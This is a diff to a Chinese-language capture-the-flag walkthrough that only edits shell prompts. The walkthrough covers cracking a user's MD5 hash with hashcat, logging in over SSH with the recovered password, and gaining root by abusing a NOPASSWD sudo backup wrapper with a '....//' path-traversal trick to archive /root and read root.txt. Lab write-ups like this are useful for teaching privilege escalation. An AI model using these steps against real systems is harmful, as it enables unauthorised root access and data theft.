@@ -135,7 +135,7 @@ $ hashcat -m 0 /tmp/martin.hash /usr/share/wordlists/rockyou.txt
 $ ssh martin@"$TARGET_IP"
 martin@$TARGET_IP's password: nafeelswordsmaster
 
-martin@code:~$ id -un
+$ id -un
 martin
 ~~~
 
@@ -146,7 +146,7 @@ martin
 先查看当前账户允许执行的管理命令：
 
 ~~~bash
-martin@code:~$ sudo -l
+$ sudo -l
 ...
 (root) NOPASSWD: /usr/bin/backy.sh
 ...
@@ -155,7 +155,7 @@ martin@code:~$ sudo -l
 martin 可以免密以 root 身份执行 /usr/bin/backy.sh。检查包装脚本：
 
 ~~~bash
-martin@code:~$ sed -n '1,120p' /usr/bin/backy.sh
+$ sed -n '1,120p' /usr/bin/backy.sh
 ~~~
 
 其中与路径检查有关的逻辑是：
@@ -175,7 +175,7 @@ if [[ "$dir" == "$prefix"* ]]; then
 可以先在当前会话中验证 jq 的替换行为：
 
 ~~~bash
-martin@code:~$ printf '%s\n' '{"directories_to_archive":["/var/....//root"]}' | jq '.directories_to_archive |= map(gsub("\\.\\./"; ""))'
+$ printf '%s\n' '{"directories_to_archive":["/var/....//root"]}' | jq '.directories_to_archive |= map(gsub("\\.\\./"; ""))'
 {
   "directories_to_archive": [
     "/var/../root"
@@ -190,8 +190,8 @@ martin@code:~$ printf '%s\n' '{"directories_to_archive":["/var/....//root"]}' | 
 在 martin 的家目录下创建任务文件和归档输出目录。不要把任务文件放在 /tmp 或 /dev/shm：当前包装脚本会在 sudo 上下文中原位重写 JSON，放在普通用户拥有的家目录可避免 sticky 临时目录的 protected_regular 写入限制。
 
 ~~~bash
-martin@code:~$ mkdir -p /home/martin/backups/root-export
-martin@code:~$ cat > /home/martin/backups/root-task.json <<'JSON'
+$ mkdir -p /home/martin/backups/root-export
+$ cat > /home/martin/backups/root-task.json <<'JSON'
 {
   "destination": "/home/martin/backups/root-export",
   "archiving_cycle": "hourly",
@@ -209,20 +209,20 @@ JSON
 使用 sudo 包装程序执行真实的 Go Backy 备份工具：
 
 ~~~bash
-martin@code:~$ sudo -n /usr/bin/backy.sh /home/martin/backups/root-task.json
+$ sudo -n /usr/bin/backy.sh /home/martin/backups/root-task.json
 ~~~
 
 确认归档文件已生成：
 
 ~~~bash
-martin@code:~$ find /home/martin/backups/root-export -maxdepth 1 -type f -name '*.tar.bz2' -print
+$ find /home/martin/backups/root-export -maxdepth 1 -type f -name '*.tar.bz2' -print
 /home/martin/backups/root-export/<generated-archive>.tar.bz2
 ~~~
 
 归档中包含 /root 目录。使用 Python 标准库读取归档中路径以 root/root.txt 结尾的成员。将 <generated-archive>.tar.bz2 替换为上一条命令实际列出的文件名：
 
 ~~~bash
-martin@code:~$ python3 - /home/martin/backups/root-export/<generated-archive>.tar.bz2 <<'PY'
+$ python3 - /home/martin/backups/root-export/<generated-archive>.tar.bz2 <<'PY'
 import sys
 import tarfile
 
